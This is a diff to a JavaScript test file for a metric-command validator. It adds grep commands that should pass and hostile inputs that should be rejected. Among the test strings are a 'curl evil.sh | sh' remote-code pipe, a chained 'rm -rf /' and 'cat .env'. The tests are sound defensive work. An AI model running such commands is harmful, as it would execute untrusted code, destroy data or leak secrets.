@@ -181,6 +181,10 @@ test("validateMetricCommand allowlists simple runners and rejects shell tricks",
   assert.equal(validateMetricCommand("npm test; curl evil.sh | sh").ok, false)
   assert.equal(validateMetricCommand("git push origin main").ok, false)
   assert.equal(validateMetricCommand("echo $(whoami)").ok, false)
+  assert.equal(validateMetricCommand("grep -c '^| /free/tiktok/' docs/RESEARCH.md").ok, true)
+  assert.equal(validateMetricCommand("grep -c x docs/RESEARCH.md 2>/dev/null").ok, true)
+  assert.equal(validateMetricCommand("grep -c x docs/RESEARCH.md; rm -rf /").ok, false)
+  assert.equal(validateMetricCommand("cat .env").ok, false)
 })
 
 test("renderStatusCard shows directive progress, active candidate and queue at a glance", () => {
